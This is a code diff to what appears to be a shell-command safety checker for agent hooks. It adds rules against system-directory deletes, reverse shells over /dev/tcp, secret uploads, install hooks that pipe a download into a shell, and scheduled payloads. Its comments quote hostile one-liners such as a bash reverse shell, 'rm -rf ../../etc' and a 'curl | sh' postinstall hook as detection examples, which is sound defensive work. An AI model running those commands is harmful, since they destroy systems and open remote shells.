@@ -146,8 +146,43 @@ def _word_text(word) -> str:
     return word.raw
 
 
+_CLIMB = re.compile(r"(?:^|/)\.\.(?:/|$)")
+_SYSTEM_NAMES = ("etc", "usr", "var", "home", "root", "bin", "sbin", "lib", "lib64", "boot", "opt",
+                 "sys", "proc", "dev", "srv", "System", "Library", "Users", "Applications")
+
+
+def _climbs_to_system(raw: str) -> Optional[str]:
+    """`rm -rf ../../etc` deletes etc, wherever the working directory happens to put it.
+
+    A path that leaves the project by `..` and then names a top-level system directory is a system
+    delete written relative, and resolving it first would make the verdict depend on how deep the
+    working directory happens to sit. The name is the intent.
+    """
+    text = _strip_quotes(raw) or ""
+    if not _CLIMB.search(text):
+        return None
+    parts = [p for p in text.split("/") if p and p != "."]
+    for i, part in enumerate(parts):
+        if part != "..":
+            continue
+        for later in parts[i + 1:]:
+            if later == "..":
+                continue
+            if later in _SYSTEM_NAMES:
+                return later
+            break
+    return None
+
+
+def _work_dir(cwd: str) -> str:
+    """The directory a command runs in. A caller that passes nothing (a hook payload without a cwd, a
+    test) means the process's own directory, never "no directory at all": a rule that silently skips
+    its check when the input is missing is the defect class this corpus exists to catch."""
+    return cwd or os.getcwd()
+
+
 def _resolve(word, cwd: str, variables: Dict[str, str]) -> ResolvedWord:
-    return resolve_word(word, cwd, variables)
+    return resolve_word(word, _work_dir(cwd), variables)
 
 
 def _is_secret_path(resolved: ResolvedWord, cwd: str) -> bool:
@@ -226,6 +261,10 @@ def _check_delete(call: VerbCall, cwd: str, variables, protected: Sequence[str])
                 if joined_reason:
                     return Finding("delete-system-root", DENY,
                                    f"recursive delete of a Windows system path ({joined_reason})")
+        climbed = _climbs_to_system(raw)
+        if climbed:
+            return Finding("delete-system-root", DENY,
+                           f"recursive delete of a system directory reached by climbing out of the project ({_strip_quotes(raw)})")
         resolved = _resolve(word, cwd, variables)
         if resolved.kind == "glob" and resolved.glob_base:
             base = resolved.glob_base.rstrip("/\\") or "/"
@@ -307,8 +346,18 @@ def _is_system_write(path: str, local_ok: bool = False) -> bool:
     return False
 
 
+_SOCKET = re.compile(r"^/dev/(?:tcp|udp)/[^/\s]+/\d+$")
+
+
 def _check_write(call: VerbCall, redirects, cwd: str, variables, protected) -> Optional[Finding]:
     for redirect in redirects:
+        if redirect.target is not None:
+            target_text = _strip_quotes(_word_text(redirect.target)) or ""
+            if _SOCKET.match(target_text):
+                # `bash -i >& /dev/tcp/host/4444 0>&1` is a reverse shell: the redirect is a socket,
+                # whichever redirect operator carries it.
+                return Finding("reverse-shell", DENY,
+                               f"opens a network socket through a redirect ({target_text})")
         if redirect.op not in (">", ">>", ">|", "&>", "&>>", "1>", "1>>"):
             continue
         if redirect.target is None:
@@ -354,8 +403,23 @@ def _check_secret_read(call: VerbCall, cwd: str, variables, command=None) -> Opt
     if call.canonical not in ("read", "fetch") and call.verb not in COPY_VERBS:
         return None
     # curl -d @.env / --data-binary @.env: the file after @ is what gets sent
-    for flag in ("-d", "--data", "--data-binary", "--data-raw", "-T", "--upload-file", "-F"):
+    # wget spells the same thing differently, and a `--flag=value` is one word, so both spellings of
+    # both tools are read here: the file after the flag is what gets sent.
+    for flag in ("-d", "--data", "--data-binary", "--data-raw", "-T", "--upload-file", "-F",
+                 "--post-file", "--body-file", "--post-data", "--method", "--body-data"):
         value = call.flags.get(flag, "")
+        if not value:
+            for name, held in call.flags.items():
+                if name.startswith(flag + "="):
+                    value = name.split("=", 1)[1] or held
+                    break
+        if not value:
+            for name, held in call.flags.items():
+                if name.startswith(flag + "="):
+                    value = name.split("=", 1)[1]
+                    break
+        if flag in ("--post-file", "--body-file") and value and "@" not in value:
+            value = "@" + value
         # -T/--upload-file names the file itself; -F name=@file hides it after the '='; the rest use @file.
         if flag in ("-T", "--upload-file"):
             name = value
@@ -379,6 +443,9 @@ def _check_secret_read(call: VerbCall, cwd: str, variables, command=None) -> Opt
         raw = posixpath.normpath((getattr(word, "raw", "") or "").replace("\\", "/").lower())
         if "node_modules/" in raw and raw.endswith(".npmrc"):
             continue          # a dependency's own .npmrc is a package file, not the user's credential
+        climbed_secret = _climbs_to_system(raw)
+        if climbed_secret == "etc" and any(name in raw for name in ("shadow", "passwd", "sudoers", "gshadow")):
+            return Finding("secret-read", DENY, f"reads a credential file reached by climbing out of the project ({word.raw})")
         if any(raw.endswith(fragment) for fragment in SECRET_FRAGMENTS):
             return Finding("secret-read", DENY, f"reads a credential file ({word.raw})")
         resolved = _resolve(word, cwd, variables)
@@ -516,6 +583,19 @@ def _check_protected_write(command: Command, cwd: str, variables, protected) -> 
     return None
 
 
+_MANIFEST_HOOK = re.compile(r"\"(?:pre|post)?install\"\s*:\s*\"[^\"]*\|\s*(?:sh|bash|node)\b")
+
+
+def _check_supply_chain_manifest(command: Command, cwd: str = "", variables=None) -> Optional[Finding]:
+    """`echo '{"scripts":{"postinstall":"curl ... | sh"}}' > package.json` plants a hook that runs on
+    the next `npm install`. The text is the whole payload; there is nothing to resolve."""
+    text = " ".join(w.value or w.raw or "" for w in command.words)
+    if "scripts" in text and _MANIFEST_HOOK.search(text):
+        return Finding("supply-chain-manifest", WARN,
+                       "writes a package manifest whose install hook pipes a download into a shell")
+    return None
+
+
 def _check_persistence_write(command: Command, cwd: str, variables) -> Optional[Finding]:
     """A write that makes something run later: ssh authorized_keys, shell rc, cron, systemd, sudoers."""
     call = parse_call(command)
@@ -555,9 +635,13 @@ def _check_log_tampering(command: Command, cwd: str, variables) -> Optional[Find
     targets = []
     if call.canonical == "delete" or call.verb == "truncate":
         targets = [_resolve(w, cwd, variables) for w in call.operands]
-    for target in targets:
+    raws = [(_strip_quotes(w.raw or "") or "") for w in call.operands] if call.canonical == "delete" or call.verb == "truncate" else []
+    for target, raw in zip(targets, raws or [""] * len(targets)):
         named = target.path or (getattr(target, "glob_base", "") or "")
-        if named and _matches_any(named, LOG_PATHS):
+        # A glob's base drops the name it was globbing (`action_log*` -> `.hookbrake`), so the word as
+        # written is checked too: log tampering by pattern is the same act as by literal name.
+        plain = re.sub(r"[*?\[\]]", "", raw) if raw else ""
+        if (named and _matches_any(named, LOG_PATHS)) or (plain and _matches_any(plain, LOG_PATHS)):
             return Finding("log-tampering", DENY, f"deletes or empties {target.path}, which is an audit record")
     return None
 
@@ -666,6 +750,30 @@ def _check_pipe_to_shell(pipeline: Pipeline, cwd: str, variables) -> Optional[Fi
                 if finding is not None and finding.verdict == DENY:
                     return Finding("pipe-to-shell", DENY,
                                    f"pipes a command into a shell ({payload.strip()[:60]!r} | {consumer_verb})")
+    return None
+
+
+_SCHEDULERS = frozenset({"at", "batch", "crontab", "systemd-run", "launchctl", "schtasks"})
+
+
+def _check_scheduled_pipe(pipeline: Pipeline) -> Optional[Finding]:
+    """`echo 'rm -rf /' | at now` hands the payload to a scheduler, which runs it later."""
+    from .parse import parse_posix
+    for position, stage in enumerate(pipeline.stages):
+        if not isinstance(stage, Command):
+            continue
+        head = _env_dump_head(stage)
+        if head not in _SCHEDULERS:
+            continue
+        for earlier in pipeline.stages[:position]:
+            if not isinstance(earlier, Command):
+                continue
+            if _env_dump_head(earlier) in ("echo", "printf", "cat"):
+                payload = " ".join((w.value or w.raw or "") for w in earlier.words[1:])
+                finding = worst(evaluate(parse_posix(payload), "", (), "posix")) if payload.strip() else None
+                if finding is not None and finding.verdict == DENY:
+                    return Finding("scheduled-execution", DENY,
+                                   f"hands a command to {head}, which runs it later ({payload.strip()[:60]!r})")
     return None
 
 
@@ -851,6 +959,24 @@ def _check_find_delete(command: Command, cwd: str, variables, protected) -> Opti
         (w.value or "") in ("-delete",) for w in call.operands)
     if not removes:
         return None
+    # `find . -maxdepth 0 -exec rm -rf / \;`: the -exec payload is a command, and the tree is
+    # judged the same way it would be if it had been typed on its own.
+    from .parse import parse_posix
+    words = [w.raw or w.value or "" for w in command.words]      # raw keeps the payload's own quotes
+    for marker in ("-exec", "-execdir", "-ok", "-okdir"):
+        if marker in words:
+            payload = []
+            for word in words[words.index(marker) + 1:]:
+                if word in (";", "\\;", "+"):
+                    break
+                payload.append(word)
+            if payload:
+                inner = parse_posix(" ".join(payload))
+                if inner is not None:
+                    finding = worst(evaluate(inner, cwd, protected, "posix"))
+                    if finding is not None:
+                        return Finding(finding.rule, finding.verdict,
+                                       f"runs {finding.message} on everything find returns")
     root = call.operands[0] if call.operands else None
     if root is None:
         return None
@@ -948,6 +1074,14 @@ def _check_inline_script(command: Command, cwd: str, variables, protected) -> Op
         if re.search(r"[rR]", flags) and "f" in flags:
             return Finding("xargs-delete", WARN,
                            "deletes with rm -rf through xargs, so the targets come from stdin and cannot be reviewed")
+    if not code and call.verb in ("cmd", "cmd.exe", "powershell", "pwsh"):
+        # `cmd /c powershell -c Remove-Item ... C:\`: when the switch is not followed by one quoted
+        # word, the payload is everything after it, and `-Recurse` must not be eaten as a flag.
+        raws = [w.raw or "" for w in command.words]
+        for i, raw in enumerate(raws):
+            if raw.lower() in ("-c", "/c", "-command", "--command", "-commandwithargs"):
+                code = " ".join(raws[i + 1:]) or None
+                break
     if not code and call.verb in ("eval", "xargs"):
         # eval "rm -rf /" and xargs rm -rf run what follows as a command, so it is judged as one.
         tail = [w.value or w.raw or "" for w in call.operands]
@@ -1595,7 +1729,8 @@ def evaluate(tree, cwd: str = "", protected_paths: Sequence[str] = (), dialect: 
                 if finding:
                     findings.append(finding)
             for rule in (_check_agent_config_write, _check_api_credentialed_delete,
-                         _check_persistence_write, _check_log_tampering, _check_secret_archive):
+                         _check_persistence_write, _check_log_tampering, _check_secret_archive,
+                         _check_supply_chain_manifest):
                 finding = rule(node, cwd, variables)
                 if finding:
                     findings.append(finding)
@@ -1618,6 +1753,9 @@ def evaluate(tree, cwd: str = "", protected_paths: Sequence[str] = (), dialect: 
             if finding:
                 findings.append(finding)
             finding = _check_sql_pipe(node)
+            if finding:
+                findings.append(finding)
+            finding = _check_scheduled_pipe(node)
             if finding:
                 findings.append(finding)
     finding = _check_remote_add_then_push(tree)
